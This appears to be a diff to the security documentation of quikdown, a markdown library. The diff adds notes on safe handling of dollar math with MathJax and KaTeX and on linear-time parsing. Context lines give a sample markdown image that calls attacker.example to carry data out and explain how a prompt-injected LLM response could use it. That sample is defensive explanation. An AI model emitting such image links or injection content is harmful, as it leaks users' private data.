@@ -155,6 +155,12 @@ To show references literally:
 
 `quikdown_bd.toMarkdown()` writes `\&` where text would otherwise read back as a reference. Given the same `allow_unsafe_html` as the render, it also writes `\<` where text would read back as a tag, so text such as `<b>` that came from `&lt;b&gt;` stays text after an edit. The editor passes its HTML mode automatically.
 
+### Dollar math (`inline_math`, `display_math`)
+
+Math is off by default (v1.3.8+). With it on, quikdown does not typeset anything: it marks the TeX up for MathJax or KaTeX, and the TeX is HTML-escaped like code, so `$<script>…</script>$` shows as text. Math is not looked for in link destinations, bare URLs or HTML tags, so a `$` in a URL or an attribute is never turned into markup.
+
+The typesetter is where TeX can do more. The editor runs MathJax with its `ui/safe` extension, in the CDN build and the standalone bundle: `\href` only makes `http` and `https` links, and TeX cannot set unsafe classes, ids or styles. The allowed protocols are set in full in quikdown's MathJax configuration, because MathJax's own default list also allows `file:`. If a MathJax is already on the page, the editor uses it as it is, with the host's configuration. If you typeset quikdown's math with your own MathJax or KaTeX, configure the same limits there (KaTeX's `trust: false`, the default, does this). With `allowExternalFetch: false` the editor never fetches MathJax from a CDN; it uses a MathJax already on the page.
+
 ### Remote images (`allow_images`)
 
 Escaping and URL sanitization stop script execution, but a markdown image is still an instruction to the browser: `![](https://attacker.example/p.png?d=...)` is fetched the moment the HTML is inserted. When the markdown comes from an LLM or agent that has seen private data, a prompt-injected response can use that request to send the data out, and any remote image lets its host see who viewed the content.
@@ -323,6 +329,8 @@ quikdown enforces automated security scanning in its build pipeline:
 All line-classification logic (HR detection, fence tracking, block categorization) uses **linear-scan functions** instead of regex where nested quantifiers would be needed. These shared utilities live in `src/quikdown_classify.js` and are consumed by both the main parser and the editor, ensuring a single source of truth with zero backtracking risk.
 
 For example, CommonMark HR detection (`---`, `***`, `_ _ _`, etc.) uses an O(n) character scan rather than the traditional `/^[-_*](\s*[-_*]){2,}\s*$/` pattern, which is vulnerable to catastrophic backtracking on adversarial input like `"- " * 1000 + "x"`.
+
+The dollar-math code is linear: an inline span cannot contain `$`, so each start scans to the next `$` or line end once. Display blocks are found by a line scanner (`scanDisplayMath` in `src/quikdown_classify.js`) rather than a regex. The inline pattern carries a reviewed `detect-unsafe-regex` suppression with that reasoning in the source, and `tests/quikdown_math.test.js` times 20,000-character runs of dollars and unmatched delimiters.
 
 ### Current scan status
 
